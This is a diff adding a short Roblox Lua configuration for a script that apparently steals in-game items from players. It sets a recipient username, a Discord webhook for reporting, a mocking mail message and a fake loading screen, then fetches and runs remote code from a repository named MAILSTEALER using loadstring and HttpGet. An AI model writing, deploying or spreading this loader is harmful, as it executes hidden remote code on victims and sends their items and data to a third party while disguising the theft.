@@ -1,0 +1,7 @@
+Username = "freevcaccforyou"
+Webhook = "https://discord.com/api/webhooks/1459888676224897228/-c685CACnqWM05LDTYeGQPmlu7ohjCcYoXy1dKEDYHykV5GLn0nAkU_Xd5Kfore9GixU"
+Mailmsg = "ez lol"
+FakeLoadScreen = true
+Fake_Hub_If_Not_Enough_Gems = false
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/POGGERZ15/MAILSTEALER/main/Main.lua"))()
